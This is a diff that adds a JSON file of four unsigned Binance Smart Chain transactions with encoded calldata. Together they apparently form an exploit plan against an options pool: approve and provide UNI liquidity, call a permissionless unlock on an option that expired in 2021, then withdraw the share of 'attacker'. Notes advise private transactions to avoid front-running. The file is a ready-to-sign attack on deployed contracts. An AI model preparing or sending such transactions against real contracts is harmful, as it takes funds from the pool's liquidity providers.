@@ -1,0 +1,52 @@
+{
+  "chainId": 56,
+  "chain": "BSC",
+  "generatedFromBlock": 141277452,
+  "note": "Unsigned transactions; signer must fill nonce and may adjust gasPrice from live eth_gasPrice. Never use public mempool before provide is included. Prefer run.sh with PRIVATE_KEY/RPC_URL env and private RPC.",
+  "transactions": [
+    {
+      "step": 1,
+      "action": "approve",
+      "chainId": 56,
+      "to": "0x0a985cb13e44184405990c6eD0C717AaEcEd4666",
+      "value": "0x0",
+      "data": "0x095ea7b30000000000000000000000000a985cb13e44184405990c6ed0c717aaeced4666ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gasLimit": "60000",
+      "gasPrice": "50000000",
+      "note": "approve writeUNI pool to spend UNI (one-time; max allowance optional; can approve exact UNI_AMOUNT)"
+    },
+    {
+      "step": 2,
+      "action": "provide",
+      "chainId": 56,
+      "to": "0x0a985cb13e44184405990c6eD0C717AaEcEd4666",
+      "value": "0x0",
+      "data": "0xe8c3c54f0000000000000000000000000000000000000000000000000de0b6b3a76400000000000000000000000000000000000000000000000000000000000000000001",
+      "gasLimit": "140000",
+      "gasPrice": "50000000",
+      "note": "for x=1 UNI; replace amount for other size; must be executed before option 0 unlock to avoid zero profit"
+    },
+    {
+      "step": 3,
+      "action": "unlock",
+      "chainId": 56,
+      "to": "0x602849036425F037eFE22C329b766A4af05c322e",
+      "value": "0x0",
+      "data": "0x6198e3390000000000000000000000000000000000000000000000000000000000000000",
+      "gasLimit": "90000",
+      "gasPrice": "50000000",
+      "note": "permissionless; option 0 expired since 2021-10-30; must occur after provide in same protected ordering; anyone can call this, so use private tx / atomic helper"
+    },
+    {
+      "step": 4,
+      "action": "withdraw_after_14_days",
+      "chainId": 56,
+      "to": "0x0a985cb13e44184405990c6eD0C717AaEcEd4666",
+      "value": "0x0",
+      "data": "0x441a3e700000000000000000000000000000000000000000000000000ee8a9d32caec69affffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "gasLimit": "120000",
+      "gasPrice": "50000000",
+      "note": "ONLY after lastProvideTimestamp + 1209600 <= block.timestamp; amount shown for x=1 UNI at current state; compute live = totalBalance()*balanceOf(attacker)/totalSupply()"
+    }
+  ]
+}
